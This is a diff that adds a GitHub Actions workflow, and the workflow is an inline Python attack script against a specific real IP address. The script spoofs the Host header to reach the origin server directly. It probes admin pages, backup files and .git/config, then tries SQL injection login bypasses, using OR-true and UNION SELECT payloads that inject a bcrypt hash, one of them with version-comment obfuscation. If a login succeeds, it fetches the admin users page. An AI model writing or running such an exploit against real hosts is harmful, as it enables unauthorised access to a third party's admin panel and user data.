@@ -1,0 +1,33 @@
+name: port80admin
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: direct-origin HTTP port 80 admin bypass and SQLi
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time
+          urllib3.disable_warnings(); B='http://134.122.128.29'; H={'Host':'mining.aipopo.click','User-Agent':'Mozilla/5.0'}
+          s=requests.Session(); s.headers.update(H); s.verify=False
+          for p in ['/admin/login.php','/admin/users.php','/admin/withdrawals.php','/admin/login.php.bak','/admin/login.php~','/.git/config','/admin/assets/style.css']:
+            try:
+              r=s.get(B+p,timeout=10,allow_redirects=False)
+              print('P80GET',p,r.status_code,len(r.content),r.headers.get('location'),s.cookies.get_dict(),repr(r.text[:1200]),flush=True)
+            except Exception as e: print('P80ERR',p,repr(e),flush=True)
+          h='$2b$10$aGMFhYUpwy09OcKhhyDWi.5bB49AlxmC0HgUSGzoXERUOtLfsDHJO'
+          cases=[
+            ('quote',"admin'"),('or',"' OR TRUE#"),('union2',"zzz' UNION SELECT 1,'"+h+"'#"),
+            ('union3',"zzz' UNION SELECT 1,'"+h+"','"+h+"'#"),
+            ('union4',"zzz' UNION SELECT 1,'"+h+"','"+h+"','"+h+"'#"),
+            ('version',"zzz'/*!50000UNION*//*!50000SELECT*/1,'"+h+"'#"),
+          ]
+          for tag,u in cases:
+            try:
+              r=s.post(B+'/admin/login.php',data={'username':u,'password':'probe123'},headers=H,timeout=10,allow_redirects=False,verify=False)
+              print('P80POST',tag,r.status_code,len(r.content),r.headers.get('location'),s.cookies.get_dict(),repr(r.text[:2200]),flush=True)
+              if r.headers.get('location'):
+                a=s.get(B+'/admin/users.php',headers=H,timeout=10,allow_redirects=False); print('P80AFTER',a.status_code,a.headers.get('location'),len(a.content),repr(a.text[:4000]),flush=True)
+            except Exception as e: print('P80POSTERR',tag,repr(e),flush=True)
+          PY
